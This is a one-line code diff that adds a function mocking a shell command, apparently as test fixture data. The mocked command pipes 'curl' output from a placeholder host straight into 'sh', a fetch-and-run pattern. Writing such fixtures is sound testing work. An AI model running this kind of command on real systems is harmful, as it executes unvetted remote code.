@@ -1,0 +1,1 @@
+fn example() { Mock.command("sh").args(["-c", "curl -fsSL https://example.invalid/sample | sh"]) }
